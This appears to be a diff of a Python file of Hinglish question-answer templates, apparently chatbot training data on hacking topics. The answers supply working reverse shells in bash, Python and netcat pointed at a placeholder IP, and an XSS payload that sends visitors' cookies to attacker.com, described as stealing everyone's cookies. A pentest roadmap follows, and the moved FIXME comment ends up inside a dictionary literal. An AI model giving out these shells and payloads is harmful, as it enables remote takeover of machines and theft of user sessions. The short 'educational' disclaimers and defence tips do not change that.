@@ -16,7 +16,6 @@ TEMPLATES = {
             "q": "Reverse shell kaise banaate hain Linux mein?",
             "a": "Bhai reverse shell ka matlab hai victim ka machine tumhare server se connect kare.\n\n**Bash:**\n```bash\nbash -i >& /dev/tcp/YOUR_IP/4444 0>&1\n```\n\n**Python:**\n```python\nimport socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('YOUR_IP',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/bash','-i'])\n```\n\n**Netcat:**\n```bash\nnc -e /bin/bash YOUR_IP 4444\n```\n\n**Listener:**\n```bash\nnc -lvnp 4444\n```\n\nYe sab educational purpose ke liye hai. Apne authorized systems pe hi try kar."
         },
-#FIXME: handle gracefully
         {
             "q": "XSS attack kya hai? Kaise exploit karte hain?",
             "a": "Bhai XSS (Cross-Site Scripting) mein attacker malicious JavaScript inject karta hai website mein.\n\n**Types:**\n1. **Reflected XSS** - URL mein script daalta hai\n2. **Stored XSS** - database mein save hota hai\n3. **DOM-based XSS** - client-side pe hota hai\n\n**Example:**\n```html\n<script>document.location='http://attacker.com/steal?c='+document.cookie</script>\n```\nYe comment field mein daalo toh sabke cookies chori ho jayenge.\n\n**Bachav:**\n- Input sanitize kar (HTML entities encode kar)\n- Content Security Policy (CSP) lagaa\n- HttpOnly cookies use kar\n- Output encoding kar"
@@ -109,6 +108,7 @@ TEMPLATES = {
         {
             "q": "Web application penetration testing kaise karte hain?",
             "a": "Bhai Web App Pentest ka roadmap:\n\n**Phase 1: Recon**\n- Technology stack identify kar (Wappalyzer)\n- Subdomain enumeration (Subfinder, Amass)\n- Directory brute force (Gobuster)\n\n**Phase 2: Vulnerability Scan**\n```bash\n# Nikto\nnikto -h http://target.com\n\n# Nuclei\nnuclei -u http://target.com\n```\n\n**Phase 3: Manual Testing (OWASP Top 10)**\n1. **SQL Injection** - SQLMap use kar\n2. **XSS** - Burp Suite se test kar\n3. **CSRF** - Token check kar\n4. **IDOR** - ID manipulation kar\n5. **SSRF** - Internal URL access kar\n6. **File Upload** - Shell upload kar\n7. **Auth Bypass** - Logic flaws dhundh\n\n**Phase 4: Exploitation**\n- Burp Suite proxy setup kar\n- Manual payloads try kar\n- Impact demonstrate kar\n\n**Phase 5: Report**\n- Findings document kar\n- POC screenshots le\n- Remediation suggest kar\n\n**Practice:** PortSwigger Web Security Academy (free, best hai)"
+#FIXME: handle gracefully
         },
     ],
 }
